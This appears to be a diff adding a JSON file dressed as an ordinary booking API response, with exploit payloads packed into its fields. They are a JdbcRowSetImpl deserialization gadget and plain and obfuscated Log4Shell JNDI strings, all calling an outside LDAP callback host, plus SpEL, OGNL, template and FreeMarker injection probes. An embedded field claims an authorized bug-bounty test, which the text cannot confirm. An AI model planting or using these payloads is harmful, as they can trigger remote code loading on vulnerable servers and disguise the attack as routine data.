@@ -1,0 +1,15 @@
+{
+  "@class": "com.sun.rowset.JdbcRowSetImpl",
+  "dataSourceName": "ldap://g1.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x",
+  "autoCommit": true,
+  "note": "h1kirasec authorized HackerOne security test - benign callback markers only",
+  "jndi": "${jndi:ldap://g2.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x}",
+  "jndi2": "${${lower:j}ndi:${lower:l}dap://g3.bjw9jkxpdgxaccvnkx96dxkv6yahed0mq.oob.jfpas.com/x}",
+  "spel": "${7*7}",
+  "ognl": "%{7*7}",
+  "tmpl": "{{7*7}}",
+  "freemarker": "${'x'?eval('1')}",
+  "message": "h1kirasec",
+  "errorCode": 0,
+  "data": {"availabilities": [], "products": [], "bookings": []}
+}
